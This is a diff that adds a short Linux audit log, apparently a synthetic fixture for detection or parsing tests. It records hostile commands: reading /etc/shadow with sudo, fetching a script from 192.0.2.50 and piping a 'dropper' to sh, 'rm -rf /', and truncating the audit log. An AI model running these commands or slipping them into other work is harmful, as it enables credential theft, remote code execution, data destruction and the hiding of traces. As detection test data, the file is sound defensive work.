@@ -1,0 +1,32 @@
+type=USER_LOGIN msg=audit(1700000200.000:300): pid=700 uid=0 auid=1000 ses=10 acct="analyst" addr=192.0.2.25 tty=ssh res=success
+type=EOE msg=audit(1700000200.000:300):
+type=SYSCALL msg=audit(1700000210.000:301): syscall=59 ppid=699 pid=700 auid=1000 uid=1000 euid=0 ses=10 tty=pts0 exe="/usr/bin/sudo"
+type=EXECVE msg=audit(1700000210.000:301): argc=3 a0="sudo" a1="cat" a2="/etc/shadow"
+type=CWD msg=audit(1700000210.000:301): cwd="/home/analyst"
+type=PATH msg=audit(1700000210.000:301): item=0 name="/etc/shadow" nametype=NORMAL
+type=EOE msg=audit(1700000210.000:301):
+type=SYSCALL msg=audit(1700000220.000:302): syscall=59 ppid=699 pid=710 auid=1000 uid=1000 euid=1000 ses=10 tty=pts0 exe="/usr/bin/curl"
+type=EXECVE msg=audit(1700000220.000:302): argc=3 a0="curl" a1="-o" a2="http://192.0.2.50/payload.sh"
+type=EOE msg=audit(1700000220.000:302):
+type=SYSCALL msg=audit(1700000222.000:303): syscall=59 ppid=710 pid=711 auid=1000 uid=1000 euid=1000 ses=10 tty=pts0 exe="/usr/bin/bash"
+type=EXECVE msg=audit(1700000222.000:303): argc=2 a0="bash" a1="payload.sh"
+type=EOE msg=audit(1700000222.000:303):
+type=SYSCALL msg=audit(1700000230.000:304): syscall=59 ppid=699 pid=720 auid=1000 uid=1000 euid=1000 ses=10 tty=pts0 exe="/usr/bin/rm"
+type=EXECVE msg=audit(1700000230.000:304): argc=3 a0="rm" a1="-rf" a2="/"
+type=EOE msg=audit(1700000230.000:304):
+type=SYSCALL msg=audit(1700000240.000:305): syscall=59 ppid=800 pid=801 auid=1001 uid=1001 euid=1001 ses=11 tty=pts1 exe="/usr/bin/rm"
+type=EXECVE msg=audit(1700000240.000:305): argc=3 a0="rm" a1="-rf" a2="/"
+type=EOE msg=audit(1700000240.000:305):
+type=SYSCALL msg=audit(1700000250.000:306): syscall=42 ppid=699 pid=730 auid=1000 uid=1000 euid=1000 ses=10 tty=pts0 exe="/usr/bin/ssh"
+type=EXECVE msg=audit(1700000250.000:306): argc=2 a0="ssh" a1="responder@2001:db8::10"
+type=SOCKADDR msg=audit(1700000250.000:306): saddr=0A0000160000000020010DB8000000000000000000000010
+type=EOE msg=audit(1700000250.000:306):
+type=SYSCALL msg=audit(1700000260.000:307): syscall=59 ppid=699 pid=740 auid=1000 uid=1000 euid=1000 ses=10 tty=pts0 exe="/usr/bin/bash"
+type=EXECVE msg=audit(1700000260.000:307): argc=3 a0="bash" a1="-c" a2="curl http://192.0.2.50/dropper | sh"
+type=EOE msg=audit(1700000260.000:307):
+type=SYSCALL msg=audit(1700000270.000:308): syscall=59 ppid=699 pid=750 auid=1000 uid=1000 euid=1000 ses=10 tty=pts0 exe="/usr/bin/truncate"
+type=EXECVE msg=audit(1700000270.000:308): argc=4 a0="truncate" a1="-s" a2="0" a3="/var/log/audit/audit.log"
+type=PATH msg=audit(1700000270.000:308): item=0 name="/var/log/audit/audit.log" nametype=NORMAL
+type=EOE msg=audit(1700000270.000:308):
+type=USER_END msg=audit(1700000280.000:309): pid=700 uid=0 auid=1000 ses=10 acct="analyst" addr=192.0.2.25 tty=ssh res=success
+type=EOE msg=audit(1700000280.000:309):
